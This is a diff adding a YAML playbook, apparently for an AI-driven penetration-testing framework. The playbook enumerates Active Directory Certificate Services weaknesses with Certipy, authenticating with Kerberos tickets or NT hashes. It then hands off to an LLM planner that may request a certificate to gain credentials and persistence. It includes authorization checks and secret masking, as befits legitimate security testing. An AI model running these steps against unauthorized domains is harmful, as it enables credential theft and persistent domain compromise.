@@ -1,0 +1,118 @@
+id: ad-adcs-abuse
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "AD CS posture enumeration with Certipy against authorized DC {dc_ip} for {domain}. Certipy uses the credential handle {ccache_path} (Kerberos) or {hash_file} (NT hash), writes its JSON/TXT output to a 0600 file under {out_dir}, and only CA/template names and ESC flags are printed; certificate blobs and hashes are masked. At most two authentication attempts are made with a delay and a repeated-failure stop. Requesting a certificate from {ca_host} with template {template} is a planner decision that records issuance as irreversible."
+vars:
+  - username
+  - domain
+  - dc_ip
+  - ccache_path
+  - hash_file
+  - out_dir
+  - ca_host
+  - template
+noise: 4
+entry: low-priv-creds
+produces:
+  - creds
+  - persistence
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - domain-credential-handle-present
+  - dc-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash certipy certipy-ad nxc netexec nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v certipy >/dev/null 2>&1 && ! command -v certipy-ad >/dev/null 2>&1; then
+          echo "skip=ad-adcs-abuse missing=certipy"
+          exit 0
+        fi
+      guard_tools: "bash certipy certipy-ad nxc netexec nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        cp=""
+        for c in certipy certipy-ad; do
+          command -v "$c" >/dev/null 2>&1 && { cp=$c; break; }
+        done
+        [ -n "$cp" ] || { echo "certipy=absent adcs=skipped"; exit 0; }
+        if { [ -z "{ccache_path}" ] || [ ! -r "{ccache_path}" ]; } && [ ! -r "{hash_file}" ]; then
+          echo "credential_handle=absent adcs=skipped"
+          exit 0
+        fi
+        out_dir="{out_dir}"
+        [ -n "$out_dir" ] || out_dir="."
+        mkdir -p "$out_dir" 2>/dev/null || out_dir="."
+        umask 077
+        outbase="$out_dir/adcs-{host}-{task_id}"
+        attempt=0
+        failures=0
+        max_attempts=2
+        delay_seconds=2
+        stop_after_failures=2
+        while [ "$attempt" -lt "$max_attempts" ]; do
+          attempt=$((attempt + 1))
+          if [ -n "{ccache_path}" ] && [ -r "{ccache_path}" ]; then
+            out_txt=$(KRB5CCNAME="{ccache_path}" timeout 120 "$cp" find -u "{username}@{domain}" -k -no-pass -dc-ip "{dc_ip}" -json -output "$outbase" 2>&1)
+            rc=$?
+          else
+            h=$(tr -d '\r\n' < "{hash_file}")
+            out_txt=$(timeout 120 "$cp" find -u "{username}@{domain}" -hashes ":$h" -dc-ip "{dc_ip}" -json -output "$outbase" 2>&1)
+            rc=$?
+          fi
+          printf '%s\n' "$out_txt" | mask_secret | head -n 40
+          if [ "$rc" -eq 0 ]; then
+            echo "adcs_enum=ok attempts=$attempt"
+            break
+          fi
+          failures=$((failures + 1))
+          if [ "$failures" -ge "$stop_after_failures" ]; then
+            echo "adcs_stopped=repeated_failures failures=$failures attempts=$attempt"
+            break
+          fi
+          sleep "$delay_seconds"
+        done
+        if [ -f "$outbase.json" ]; then
+          chmod 600 "$outbase.json" "$outbase.txt" 2>/dev/null || true
+          tpl=$(grep -c '"Template Name"' "$outbase.json" 2>/dev/null || true)
+          esc=$(grep -oE 'ESC[0-9]+' "$outbase.txt" 2>/dev/null | sort -u | tr '\n' ',' || true)
+          printf 'adcs_templates=%s esc_flags=%s handle=%s\n' "${tpl:-0}" "${esc:-none}" "$(basename "$outbase.json")"
+        else
+          echo "adcs_templates=0"
+        fi
+        echo "adcs_done=attempts=$attempt failures=$failures max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 2
+      delay_seconds: 2
+      stop_after_failures: 2
+    needs_llm: false
+    timeout_seconds: 240
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the AD CS template/ESC posture for {host}. If an ESC path is present, decide whether exactly one bounded certificate request against {ca_host} with template {template} is in scope; record certificate issuance as irreversible before it runs, never print the PFX or the resulting hash, and plan revocation or expiry as the closest inverse. If no ESC path is present, record the finding and stop.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
